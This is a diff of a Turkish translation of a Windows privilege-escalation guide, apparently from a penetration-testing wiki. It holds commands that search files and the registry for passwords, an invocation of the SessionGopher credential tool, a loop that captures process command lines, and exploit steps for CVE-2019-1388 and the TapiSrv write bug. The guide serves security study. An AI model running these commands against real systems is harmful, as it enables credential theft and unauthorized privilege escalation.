+Kimlik bilgilerine ilişkin ipuçları için erişilebilir mesajlaşma istemcisi profil veritabanlarını, notları ve alınan dosyaları da inceleyin. Bir BitLocker kurtarma dışa aktarımı HTML veya TXT biçiminde, bazen adlandırılmış bir yedek arşivinin içinde saklanabilir. Bu tür materyaller, eski yedekleri içeren ayrı bir şifrelenmiş veri birimine erişim sağlayabilir; birimi ve arşivi yalnızca erişim yetkiniz varsa inceleyin. Bir yedek `NTDS.dit` içeriyorsa, çevrimdışı etki alanı kimlik bilgilerinin kurtarılması için [yedekleme ve ayrıcalıklı gruplar iş akışında](../active-directory-methodology/privileged-groups-and-token-privileges.md) açıklandığı gibi eşleşen `SYSTEM` hive'ı da gerekir. Dosya adları ve kilitli bir birim, kullanılabilir bir kurtarma anahtarının veya etki alanı yedeğinin bulunduğunu tek başına kanıtlamaz.
 
-Çeşitli programlar tarafından kaydedilmiş **parolaları kurtarmak** için şunu kullanabilirsiniz: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
+Çeşitli programlar tarafından kaydedilmiş **parolaları kurtarmak** için şunları kullanabilirsiniz: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
 
-### Kayıt defterinin içinde
+### <span class="translation-source-anchor" id="inside-the-registry"></span>Kayıt defterinde
 
 **Kimlik bilgileri içerebilecek diğer kayıt defteri anahtarları**
 
@@ -2061,17 +2062,17 @@ reg query "HKCU\Software\TightVNC\Server"
 reg query "HKCU\Software\OpenSSH\Agent\Key"
 ```
 
-[**Registry'den openssh anahtarlarını çıkarın.**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
+[**Kayıt defterinden OpenSSH anahtarlarını çıkarın.**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
 
-### Tarayıcı Geçmişi
+### <span class="translation-source-anchor" id="browsers-history"></span>Tarayıcı geçmişi
 
 **Chrome veya Firefox** parolalarının saklandığı veritabanlarını kontrol etmelisiniz.\
 **Chrome, Edge veya Firefox** parolalarının saklandığı veritabanlarını kontrol etmelisiniz.\
-Ayrıca tarayıcıların geçmişini, yer işaretlerini ve favorilerini de kontrol edin; bazı **parolalar** burada saklanıyor olabilir.
+Ayrıca tarayıcıların geçmişini, yer işaretlerini ve sık kullanılanlarını kontrol edin; bazı **parolalar** orada saklanıyor olabilir.
 
-Geçerli kullanıcının standart Edge **Default** profili için `Login Data`, `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default` konumundadır; `Local State` ise üst dizin olan `User Data` içindedir. [Microsoft varsayılan profil konumunu belgeliyor](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); başka bir profil veya `UserDataDir` ilkesi bu konumu değiştirebilir. Dosyaların mevcut olması yalnızca kimlik bilgisi deposu olabileceğine dair bir ipucudur: okunabilir dosyaları, ilgili kullanıcının DPAPI bağlamını veya yetkili başka anahtar materyalini ve kaydedilmiş bir oturum açma bilgisinin daha ayrıcalıklı bir hesaba ait olup olmadığını doğrulayın. Yalnızca yolları listelemek için veritabanını açmak veya şifresi çözülmüş parolaları yazdırmak gerekmez.
+Geçerli kullanıcının standart Edge **Default** profili için `Login Data`, `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default` konumunda; `Local State` ise üst dizin olan `User Data` dizinindedir. [Microsoft varsayılan profil konumunu belgeliyor](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); başka bir profil veya `UserDataDir` ilkesi bu konumu değiştirebilir. Dosyaların mevcut olması yalnızca bir kimlik bilgisi deposuna ilişkin ipucudur: dosyaların okunabilir olduğunu, ilgili kullanıcının DPAPI bağlamının veya yetkili başka bir anahtar materyalinin kullanılabildiğini ve kayıtlı bir oturum açma bilgisinin daha ayrıcalıklı bir hesaba ait olup olmadığını doğrulayın. Yalnızca yolları listelemek için veritabanını açmak veya şifresi çözülmüş parolaları yazdırmak gerekmez.
 
-Firefox için [Mozilla, bir profilin `key4.db` ve `logins.json` dosyalarının eşleşen anahtar ve şifrelenmiş oturum açma dosyaları olduğunu belgeliyor](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile). Bu dosyaların mevcut olması yalnızca bir ipucudur: kimlik bilgilerinin kullanılabilir olduğu sonucuna varmadan önce her iki dosyanın da okunabilir olup olmadığını, kayıtlı girişlerin bulunup bulunmadığını ve anahtarın Primary Password ile korunup korunmadığını kontrol edin. Kurtarılan bir kimlik bilgisi bir etki alanı hesabına aitse, bu hesabın etkin grup denetimi haklarını ve grubun [LAPS parola okuma veya şifre çözme haklarını](../active-directory-methodology/laps.md) ayrı ayrı inceleyin; yalnızca tarayıcı kalıntıları bir yönetici erişim yolu olduğunu kanıtlamaz.
+Firefox için [Mozilla,](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) bir profilin `key4.db` ve `logins.json` dosyalarının eşleşen anahtar ve şifrelenmiş oturum açma dosyaları olduğunu belgeliyor. Bu dosyaların mevcut olması yalnızca bir ipucudur: kimlik bilgilerinin kullanılabilir olduğu sonucuna varmadan önce her iki dosyanın da okunabilir olup olmadığını, kayıtlı girişlerin bulunup bulunmadığını ve anahtarın bir Birincil Parolayla korunup korunmadığını kontrol edin. Kurtarılan bir kimlik bilgisi etki alanı hesabına aitse, bu hesabın etkin grup denetimi haklarını ve grubun [LAPS parolasını okuma veya şifresini çözme haklarını](../active-directory-methodology/laps.md) ayrı ayrı inceleyin; yalnızca tarayıcı kalıntıları bir yönetici erişim yolunun bulunduğunu kanıtlamaz.
 
 Tarayıcılardan parola çıkarmaya yönelik araçlar:
 
@@ -2080,28 +2081,28 @@ Tarayıcılardan parola çıkarmaya yönelik araçlar:
 - [**SharpChromium**](https://github.com/djhohnstein/SharpChromium)
 - [**SharpDPAPI**](https://github.com/GhostPack/SharpDPAPI)
 
-### **COM DLL Overwriting**
+### <span class="translation-source-anchor" id="com-dll-overwriting"></span>**COM DLL Üzerine Yazma**
 
-**Component Object Model (COM)**, farklı dillerde yazılmış yazılım bileşenleri arasında **iletişim** kurulmasını sağlayan, Windows işletim sisteminde yerleşik bir teknolojidir. Her COM bileşeni bir **sınıf kimliği (CLSID) ile tanımlanır** ve her bileşen, arayüz kimlikleriyle (IID'ler) tanımlanan bir veya daha fazla arayüz aracılığıyla işlevsellik sunar.
+**Bileşen Nesne Modeli (COM)** , Windows işletim sisteminde yerleşik olarak bulunan ve farklı dillerdeki yazılım bileşenleri arasında **iletişim kurulmasını** sağlayan bir teknolojidir. Her COM bileşeni **bir sınıf kimliği (CLSID) aracılığıyla tanımlanır** ve her bileşen, arayüz kimlikleri (IID'ler) aracılığıyla tanımlanan bir veya daha fazla arayüz üzerinden işlevsellik sunar.
 
-COM sınıfları ve arayüzleri sırasıyla **HKEY\CLASSES\ROOT\CLSID** ve **HKEY\CLASSES\ROOT\Interface** altında registry'de tanımlanır. Bu registry, **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** birleştirilerek oluşturulur ve sonuç **HKEY\CLASSES\ROOT** olur.
+COM sınıfları ve arayüzleri sırasıyla kayıt defterinde **HKEY\CLASSES\ROOT\CLSID** ve **HKEY\CLASSES\ROOT\Interface** altında tanımlanır. Bu kayıt defteri, **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT.** birleştirilerek oluşturulur.
 
-Bu registry'nin CLSID'leri içinde, bir **DLL'yi** gösteren **varsayılan değer** ile **Apartment** (Single-Threaded), **Free** (Multi-Threaded), **Both** (Single veya Multi) ya da **Neutral** (Thread Neutral) olabilen **ThreadingModel** adlı bir değer içeren **InProcServer32** alt anahtarını bulabilirsiniz.
+Bu kayıt defterinin CLSID'leri içinde, **InProcServer32** alt kayıt defterini bulabilirsiniz. Bu kayıt defteri, bir **varsayılan değeri** ile bir **DLL** 'e işaret eder ve **ThreadingModel** adlı değeri **Apartment** (Tek İş Parçacıklı), **Free** (Çok İş Parçacıklı), **Both** (Tek veya Çok İş Parçacıklı) ya da **Neutral** (İş Parçacığından Bağımsız) olabilir.
 
-![Tarayıcı Geçmişi - COM DLL Overwriting: Bu registry'nin CLSID'leri içinde, bir DLL'yi gösteren varsayılan değer ile bir değer içeren InProcServer32 alt anahtarını bulabilirsiniz...](<../../images/image (729).png>)
+![Tarayıcı Geçmişi - COM DLL Üzerine Yazma: Bu kayıt defterinin CLSID'leri içinde, bir DLL'ye işaret eden varsayılan değeri ve ... değerini içeren InProcServer32 alt kayıt defterini bulabilirsiniz.](<../../images/image (729).png>)
 
-Temel olarak, çalıştırılacak **DLL'lerden herhangi birinin üzerine yazabilirseniz**, bu DLL farklı bir kullanıcı tarafından çalıştırıldığında **yetki yükseltebilirsiniz**.
+Temel olarak, çalıştırılacak DLL'lerden herhangi birinin **üzerine yazabilirseniz** , bu DLL farklı bir kullanıcı tarafından çalıştırılacaksa **ayrıcalıkları yükseltebilirsiniz** .
 
-Saldırganların kalıcılık sağlamak için COM Hijacking'i nasıl kullandığını öğrenmek için şuraya bakın:
+Saldırganların kalıcılık mekanizması olarak COM ele geçirmeyi nasıl kullandığını öğrenmek için şuraya bakın:
 
 
 {{#ref}}
 com-hijacking.md
 {{#endref}}
 
-### **Dosyalarda ve registry'de genel parola araması**
+### <span class="translation-source-anchor" id="generic-password-search-in-files-and-registry"></span>**Dosyalarda ve kayıt defterinde genel parola araması**
 
-**Dosya içeriklerinde arama**
+**Dosya içeriğinde arama**
 
 ```bash
 cd C:\ & findstr /SI /M "password" *.xml *.ini *.txt
@@ -2109,7 +2110,7 @@ findstr /si password *.xml *.ini *.txt *.config
 findstr /spin "password" *.*
 ```
 
-**Belirli bir dosya adını arayın**
+**Belirli bir dosya adına sahip dosyayı arama**
 
 ```bash
 dir /S /B *pass*.txt == *pass*.xml == *pass*.ini == *cred* == *vnc* == *.config*
@@ -2117,7 +2118,7 @@ where /R C:\ user.txt
 where /R C:\ *.ini
 ```
 
-**Anahtar adları ve parolalar için kayıt defterinde arama yapın**
+**Kayıt defterinde anahtar adlarını ve parolaları arama**
 
 ```bash
 REG QUERY HKLM /F "password" /t REG_SZ /S /K
@@ -2126,13 +2127,13 @@ REG QUERY HKLM /F "password" /t REG_SZ /S /d
 REG QUERY HKCU /F "password" /t REG_SZ /S /d
 ```
 
-### Parolaları arayan araçlar
+### <span class="translation-source-anchor" id="tools-that-search-for-passwords"></span>Parola arayan araçlar
 
-[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **bir msf** plugin'idir. Bu plugin'i, kurbanın içinde kimlik bilgilerini arayan her Metasploit POST module'ünü **otomatik olarak çalıştırmak** için oluşturdum.\
-[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite), bu sayfada bahsedilen parolaları içeren tüm dosyaları otomatik olarak arar.\
-[**Lazagne**](https://github.com/AlessandroZ/LaZagne), bir sistemden parola çıkarmak için kullanılan başka bir harika araçtır.
+[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **bir msf eklentisidir.** Bu eklentiyi, kurbanın sisteminde kimlik bilgilerini arayan her Metasploit POST modülünü **otomatik olarak çalıştırmak** için oluşturdum.\
+[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite), bu sayfada belirtilen parolaları içeren tüm dosyaları otomatik olarak arar.\
+[**Lazagne**](https://github.com/AlessandroZ/LaZagne), bir sistemden parola çıkarmak için kullanılan bir başka harika araçtır.
 
-[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) aracı, bu verileri düz metin olarak kaydeden çeşitli araçların **oturumlarını**, **kullanıcı adlarını** ve **parolalarını** arar (PuTTY, WinSCP, FileZilla, SuperPuTTY ve RDP)
+[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) aracı, bu verileri düz metin olarak kaydeden çeşitli araçların **oturumlarını**, **kullanıcı adlarını** ve **parolalarını** arar (PuTTY, WinSCP, FileZilla, SuperPuTTY ve RDP).
 
 ```bash
 Import-Module path\to\SessionGopher.ps1;
@@ -2141,30 +2142,30 @@ Invoke-SessionGopher -AllDomain -o
 Invoke-SessionGopher -AllDomain -u domain.com\adm-arvanaghi -p s3cr3tP@ss
 ```
 
-## Leaked Handlers
+## <span class="translation-source-anchor" id="leaked-handlers"></span>Sızdırılmış Tanıtıcılar
 
-**SYSTEM olarak çalışan bir process'in full access ile yeni bir process** (`OpenProcess()`) **açtığını** hayal edin. Aynı process, **ana process'in tüm açık handle'larını devralan düşük ayrıcalıklı yeni bir process de oluşturur** (`CreateProcess()`).\
-Ardından, **düşük ayrıcalıklı process'e full access'iniz varsa**, `OpenProcess()` ile oluşturulan **ayrıcalıklı process'e ait açık handle'ı alabilir** ve **shellcode inject edebilirsiniz**.\
-Bu zafiyetin **nasıl tespit edilip exploit edileceği** hakkında daha fazla bilgi için [bu örneği okuyun.](leaked-handle-exploitation.md)\
-Farklı izin düzeyleriyle devralınan process ve thread'lere ait daha fazla açık handle'ın (yalnızca full access değil) nasıl test edilip kötüye kullanılacağına dair daha kapsamlı bir açıklama için [**bu diğer yazıyı okuyun**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
+SYSTEM olarak çalışan bir işlemin **yeni bir işlem açtığını** (`OpenProcess()`) **tam erişimle** düşünün. Aynı işlem **ayrıca yeni bir işlem oluşturur** (`CreateProcess()`) ve **ana işlemin tüm açık tanıtıcılarını devralan düşük ayrıcalıklı** bu işlemi başlatır.\
+Ardından, **düşük ayrıcalıklı işleme tam erişiminiz varsa**, `OpenProcess()` ile oluşturulan **ayrıcalıklı işleme ait açık tanıtıcıyı** alabilir ve **bir kabuk kodu enjekte edebilirsiniz**.\
+[Bu güvenlik açığının **nasıl tespit edilip istismar edileceği** hakkında daha fazla bilgi için bu örneği okuyun.](leaked-handle-exploitation.md)\
+[Farklı izin düzeylerine sahip (yalnızca tam erişim değil) süreçler ve iş parçacıkları tarafından devralınan daha fazla açık tanıtıcının nasıl test edilip kötüye kullanılacağına dair daha kapsamlı bir açıklama için **bu diğer gönderiyi okuyun**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
 
-## Named Pipe Client Impersonation
+## <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>Adlandırılmış Boru İstemcisinin Kimliğine Bürünme
 
-**Pipe** olarak adlandırılan paylaşımlı bellek segmentleri, process'ler arasında iletişim ve veri aktarımı sağlar.
+**Boru** olarak adlandırılan paylaşımlı bellek bölümleri, süreçler arası iletişimi ve veri aktarımını sağlar.
 
-Windows, ilgisiz process'lerin farklı ağlar üzerinden bile veri paylaşmasına olanak tanıyan **Named Pipes** adlı bir özellik sunar. Bu, rollerin **named pipe server** ve **named pipe client** olarak tanımlandığı client/server mimarisine benzer.
+Windows, ilgisiz süreçlerin farklı ağlar üzerinden bile veri paylaşmasına olanak tanıyan **Adlandırılmış Borular** adlı bir özellik sunar. Bu, rollerin **adlandırılmış boru sunucusu** ve **adlandırılmış boru istemcisi** olarak tanımlandığı istemci/sunucu mimarisine benzer.
 
-Bir **client** pipe üzerinden veri gönderdiğinde, pipe'ı kuran **server**, gerekli **SeImpersonate** haklarına sahip olması koşuluyla **client'ın kimliğine bürünebilir**. Taklit edebileceğiniz bir pipe üzerinden iletişim kuran **ayrıcalıklı bir process** bulursanız, kurduğunuz pipe ile etkileşime girdiğinde o process'in kimliğini benimseyerek **daha yüksek ayrıcalıklar elde edebilirsiniz**. Böyle bir saldırının nasıl gerçekleştirileceğine dair faydalı kılavuzları [**burada**](named-pipe-client-impersonation.md) ve [**burada**](#from-high-integrity-to-system) bulabilirsiniz.
+Bir **istemci** bir boru üzerinden veri gönderdiğinde, boruyu kuran **sunucu** , gerekli **SeImpersonate** haklarına sahip olması koşuluyla **istemcinin** kimliğini **üstlenebilir** . Taklit edebileceğiniz bir boru üzerinden iletişim kuran **ayrıcalıklı bir süreci** tespit etmek, kurduğunuz boruyla etkileşime girdikten sonra bu sürecin kimliğini üstlenerek **daha yüksek ayrıcalıklar elde etme** fırsatı sunar. Böyle bir saldırıyı gerçekleştirme yönergeleri için [**burada**](named-pipe-client-impersonation.md) ve [**burada**](#from-high-integrity-to-system) yararlı kılavuzlar bulabilirsiniz.
 
-Ayrıca aşağıdaki araç, **burp gibi bir araçla named pipe iletişimini yakalamanızı sağlar:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **Bu araç ise privesc fırsatlarını bulmak için tüm pipe'ları listeleyip görüntülemenizi sağlar:** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
+Ayrıca aşağıdaki araç, burp gibi bir araçla adlandırılmış boru iletişimini **kesmenizi sağlar:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **ve bu araç, ayrıcalık yükseltme yollarını bulmak için tüm boruları listeleyip görüntülemenizi sağlar** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
 
-## Telephony tapsrv remote DWORD write to RCE
+## <span class="translation-source-anchor" id="telephony-tapsrv-remote-dword-write-to-rce"></span>Telephony tapsrv uzaktan DWORD yazma yoluyla RCE
 
-Server mode'daki Telephony service (TapiSrv), `\\pipe\\tapsrv` (MS-TRP) yolunu kullanıma açar. Remote bir authenticated client, mailslot tabanlı async event yolunu kötüye kullanarak `ClientAttach` işlemini, `NETWORK SERVICE` tarafından yazılabilir mevcut herhangi bir dosyaya yönelik rastgele bir **4-byte write** işlemine dönüştürebilir. Ardından Telephony admin haklarını elde edip service olarak rastgele bir DLL yükleyebilir. Tam akış:
+Telephony hizmeti (TapiSrv), sunucu modunda `\\pipe\\tapsrv` (MS-TRP) uç noktasını kullanıma sunar. Uzaktan kimliği doğrulanmış bir istemci, posta yuvası tabanlı eşzamansız olay yolunu kötüye kullanarak `ClientAttach` işlemini, `NETWORK SERVICE` tarafından yazılabilir mevcut herhangi bir dosyaya rastgele bir **4 baytlık yazma** işlemine dönüştürebilir; ardından Telephony yöneticisi haklarını elde edip hizmet olarak rastgele bir DLL yükleyebilir. İşleyişin tamamı:
 
-- `pszDomainUser` değerini yazılabilir, mevcut bir yol olarak ayarlayarak `ClientAttach` çağrısı yapın → service, dosyayı `CreateFileW(..., OPEN_EXISTING)` ile açar ve async event yazımları için kullanır.
-- Her event, `Initialize` içindeki saldırgan denetimindeki `InitContext` değerini bu handle'a yazar. `LRegisterRequestRecipient` (`Req_Func 61`) ile bir line app kaydedin, `TRequestMakeCall` (`Req_Func 121`) tetikleyin, `GetAsyncEvents` (`Req_Func 0`) ile alın, ardından deterministik yazımları tekrarlamak için kaydı kaldırıp shutdown işlemini gerçekleştirin.
-- `C:\Windows\TAPI\tsec.ini` dosyasındaki `[TapiAdministrators]` bölümüne kendinizi ekleyin, yeniden bağlanın ve `NETWORK SERVICE` olarak `TSPI_providerUIIdentify` çalıştırmak için rastgele bir DLL yolu ile `GetUIDllName` çağrısı yapın.
+- `pszDomainUser` değeri yazılabilir mevcut bir yola ayarlanmış `ClientAttach` → hizmet, dosyayı `CreateFileW(..., OPEN_EXISTING)` üzerinden açar ve eşzamansız olay yazmaları için kullanır.
+- Her olay, saldırganın denetimindeki `InitContext` değerini `Initialize` üzerinden bu tanıtıcıya yazar. `LRegisterRequestRecipient` (`Req_Func 61`) ile bir hat uygulaması kaydedin, `TRequestMakeCall` (`Req_Func 121`) tetikleyin, `GetAsyncEvents` (`Req_Func 0`) üzerinden alın, ardından deterministik yazmaları yinelemek için kaydı silin/kapatın.
+- `C:\Windows\TAPI\tsec.ini` dosyasındaki `[TapiAdministrators]` grubuna kendinizi ekleyin, yeniden bağlanın ve ardından hizmetin `NETWORK SERVICE` olarak `TSPI_providerUIIdentify` işlevini çalıştırması için rastgele bir DLL yolu ile `GetUIDllName` çağrısı yapın.
 
 Daha fazla ayrıntı:
 
@@ -2172,23 +2173,23 @@ Daha fazla ayrıntı:
 telephony-tapsrv-arbitrary-dword-write-to-rce.md
 {{#endref}}
 
-## Misc
+## <span class="translation-source-anchor" id="misc"></span>Çeşitli
 
-### Windows'ta bir şeyler çalıştırabilecek dosya uzantıları
+### <span class="translation-source-anchor" id="file-extensions-that-could-execute-stuff-in-windows"></span>Windows'ta bir şeyleri çalıştırabilen dosya uzantıları
 
-**[https://filesec.io/](https://filesec.io/)** sayfasına göz atın.
+Şu sayfaya göz atın **[https://filesec.io/](https://filesec.io/)**
 
-### Markdown renderers aracılığıyla Protocol handler / ShellExecute kötüye kullanımı
+### <span class="translation-source-anchor" id="protocol-handler--shellexecute-abuse-via-markdown-renderers"></span>Markdown oluşturucuları üzerinden protokol işleyicisi / ShellExecute kötüye kullanımı
 
-`ShellExecuteExW`'ye iletilen tıklanabilir Markdown bağlantıları, tehlikeli URI handler'larını (`file:`, `ms-appinstaller:` veya kayıtlı herhangi bir scheme) tetikleyerek saldırgan denetimindeki dosyaları mevcut kullanıcı olarak çalıştırabilir. Bkz.:
+`ShellExecuteExW`'ye iletilen tıklanabilir Markdown bağlantıları tehlikeli URI işleyicilerini (`file:`, `ms-appinstaller:` veya kayıtlı herhangi bir şema) tetikleyebilir ve saldırganın denetimindeki dosyaları geçerli kullanıcı olarak çalıştırabilir. Bkz.:
 
 {{#ref}}
 ../protocol-handler-shell-execute-abuse.md
 {{#endref}}
 
-### **Parolalar için Command Line izleme**
+### <span class="translation-source-anchor" id="monitoring-command-lines-for-passwords"></span>**Parolalar için Komut Satırlarını İzleme**
 
-Bir kullanıcı olarak shell aldığınızda, **command line üzerinde kimlik bilgilerini ileten** zamanlanmış görevler veya çalıştırılan başka process'ler olabilir. Aşağıdaki script, her iki saniyede bir process command line'larını yakalar ve mevcut durumu önceki durumla karşılaştırarak değişiklikleri çıktı olarak verir.
+Kullanıcı olarak bir kabuk elde ettiğinizde, **kimlik bilgilerini komut satırında ileten** zamanlanmış görevler veya çalışan başka süreçler olabilir. Aşağıdaki betik, süreç komut satırlarını iki saniyede bir yakalar ve geçerli durumu önceki durumla karşılaştırarak farklılıkları gösterir.
 
 ```bash
 while($true)
@@ -2200,13 +2201,13 @@ while($true)
 }
 ```
 
-## Süreçlerden parola çalma
+## <span class="translation-source-anchor" id="stealing-passwords-from-processes"></span>Süreçlerden parola çalma
 
-## Düşük yetkili kullanıcıdan NT\AUTHORITY SYSTEM’e (CVE-2019-1388) / UAC Bypass
+## <span class="translation-source-anchor" id="from-low-priv-user-to-ntauthority-system-cve-2019-1388--uac-bypass"></span>Düşük ayrıcalıklı kullanıcıdan NT\AUTHORITY SYSTEM'e (CVE-2019-1388) / UAC Atlatma
 
-Grafik arayüze (konsol veya RDP üzerinden) erişiminiz varsa ve UAC etkinse, Microsoft Windows’un bazı sürümlerinde ayrıcalıksız bir kullanıcı olarak terminali veya "NT\AUTHORITY SYSTEM" gibi başka bir süreci çalıştırmak mümkündür.
+Grafik arayüze (konsol veya RDP üzerinden) erişiminiz varsa ve UAC etkinse, Microsoft Windows'un bazı sürümlerinde ayrıcalıksız bir kullanıcıdan bir terminali veya "NT\AUTHORITY SYSTEM" gibi başka herhangi bir süreci çalıştırmak mümkündür.
 
-Bu sayede aynı güvenlik açığıyla hem ayrıcalıkları yükseltmek hem de UAC’yi atlatmak mümkündür. Ayrıca herhangi bir şey yüklemeye gerek yoktur ve işlem sırasında kullanılan ikili dosya Microsoft tarafından imzalanmış ve yayımlanmıştır.
+Bu, aynı güvenlik açığını kullanarak ayrıcalıkları yükseltmeyi ve UAC'yi aynı anda atlatmayı mümkün kılar. Ayrıca herhangi bir şey yüklemek gerekmez ve işlem sırasında kullanılan ikili dosya Microsoft tarafından imzalanmış ve yayımlanmıştır.
 
 Etkilenen sistemlerden bazıları şunlardır:
 
@@ -2232,7 +2233,7 @@ Windows 10 1703	15063	link NOT opened
 Windows 10 1709	16299	link NOT opened
 ```
 
-Bu güvenlik açığından yararlanmak için aşağıdaki adımları gerçekleştirmek gerekir:
+Bu güvenlik açığından yararlanmak için aşağıdaki adımları uygulamak gerekir:
 
 ```
 1) Right click on the HHUPD.EXE file and run it as Administrator.
@@ -2252,44 +2253,44 @@ Bu güvenlik açığından yararlanmak için aşağıdaki adımları gerçekleş
 8) Remember to cancel setup and the UAC prompt to return to your desktop.
 ```
 
-GitHub deposunda gerekli tüm dosyalar ve bilgiler mevcut:
+Gerekli tüm dosya ve bilgiler aşağıdaki GitHub deposunda bulunur:
 
 https://github.com/jas502n/CVE-2019-1388<sup>[[35]](#references)</sup>
 
-## Administrator Medium'dan High Integrity Level'a / UAC Bypass
+## <span class="translation-source-anchor" id="from-administrator-medium-to-high-integrity-level--uac-bypass"></span>Yönetici Orta Düzeyinden Yüksek Bütünlük Düzeyine / UAC Atlatma
 
-**Integrity Levels** hakkında bilgi edinmek için bunu okuyun:
+Bütünlük Düzeyleri hakkında **bilgi edinmek için bunu okuyun**:
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-Ardından **UAC ve UAC bypasses** hakkında bilgi edinmek için bunu okuyun:
+Ardından UAC ve UAC atlatmaları hakkında bilgi edinmek için **bunu okuyun:**
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/uac-user-account-control.md
 {{#endref}}
 
-## Sunulan Bir Kök Dizine Upload Directory Junctions
+## <span class="translation-source-anchor" id="upload-directory-junctions-into-a-served-root"></span>Dizin Bağlantılarını Sunulan Bir Kök Dizine Yükleme
 
-Bir uygulama tahmin edilebilir bir upload alt dizini oluşturabilir, çağıranın sağladığı bir dosya adını bu dizine yazabilir ve ardından dosyayı işleyebilir. Düşük ayrıcalıklı bir kullanıcı sunucu tarafındaki yazma işleminden önce bu alt dizini kaldırıp NTFS junction ile değiştirebiliyorsa, yazma işlemi junction'ı izleyerek web sunucusunun sunduğu bir dizine ulaşabilir. Sunucu bu dosya türünü çalıştırıyorsa, buraya konulan bir script web-service kimliğiyle çalışabilir. Bu, uygulamaya özgü bir arbitrary-write sınırıdır; yazılabilir bir upload dizini veya mevcut bir junction tek başına bunu kanıtlamaz.
+Bir uygulama, tahmin edilebilir bir yükleme alt dizini oluşturabilir, çağıranın sağladığı dosya adını bu dizine yazabilir ve ardından dosyayı işleyebilir. Düşük ayrıcalıklı bir kullanıcı, sunucu tarafındaki yazma işleminden önce bu alt dizini kaldırıp bir NTFS bağlantısıyla değiştirebiliyorsa, yazma işlemi bağlantıyı izleyerek web üzerinden sunulan bir dizine yönlenebilir. Sunucu bu dosya türünü çalıştırıyorsa, buraya yerleştirilen bir betik web hizmeti kimliğiyle çalışabilir. Bu, uygulamaya özgü bir keyfî yazma sınırıdır; yazılabilir bir yükleme dizini veya mevcut bir bağlantı tek başına bunu kanıtlamaz.
 
-Upload handler'daki tam path oluşturma mantığını ve zamanlamasını, kullanıcının alt dizindeki etkin silme/oluşturma izinlerini, hedefin etkin ACL'lerini, yazıcı işlemin reparse point'leri izleyip izlemediğini ve web sunucusunun hedefteki dosyaları çalıştırıp çalıştırmadığını kontrol edin. Yazıcı ve web sunucusu işlemlerinin kimliklerini ayrı ayrı doğrulayın. Pasif envanter, dizin ACL'lerini ve reparse metadata'sını gösterebilir; ancak handler'ın davranışını veya gelecekte yapılacak bir junction değişimini ortaya koyamaz. Çalıştırma bir service account kimliğiyle gerçekleşirse, ayrı bir token-privilege yolunu değerlendirmeden önce **gerçek process token'ını** inceleyin.
+Yükleme işleyicisindeki tam yol oluşturma işlemini ve zamanlamayı, kullanıcının alt dizin üzerindeki etkin silme/oluşturma izinlerini, hedefin etkin ACL'lerini, yazıcının yeniden ayrıştırma noktalarını izleyip izlemediğini ve web sunucusunun hedefteki dosyaları çalıştırıp çalıştırmadığını denetleyin. Yazıcının ve web sunucusunun süreç kimliklerini ayrı ayrı doğrulayın. Pasif envanter, dizin ACL'lerini ve yeniden ayrıştırma meta verilerini gösterebilir; ancak işleyicinin davranışını veya gelecekte gerçekleşebilecek bir bağlantı değişimini ortaya koyamaz. Çalıştırma bir hizmet hesabı altında gerçekleşirse, ayrı bir belirteç ayrıcalığı yolunu değerlendirmeden önce **gerçek süreç belirtecini** inceleyin.
 
-## WNF ile tetiklenen ayrıcalıklı scheduled-task temizliği
+## <span class="translation-source-anchor" id="wnf-triggered-privileged-scheduled-task-cleanup"></span>WNF ile tetiklenen ayrıcalıklı zamanlanmış görev temizliği
 
-Elle çalıştırmayı reddeden bir scheduled task yine de ayrıcalıksız bir tetikleme yöntemi sunabilir. Ayrıcalıklı bir task'ı denetlerken XML'ini dışa aktarın ve task DACL'sinin, principal'ının ve action'ının yanı sıra **tüm** trigger'ları inceleyin. Özellikle bir `WnfStateChangeTrigger`, Windows Notification Facility (WNF) state'ini belirtir; bu güvenlik uygulanabilir state mevcut kullanıcının güncelleme yayımlamasına izin veriyorsa, kullanıcı `<AllowStartOnDemand>false</AllowStartOnDemand>` ayarına rağmen task'ı yapılandırılmış kimliğiyle dolaylı olarak başlatabilir.<sup>[[43]](#references)</sup>
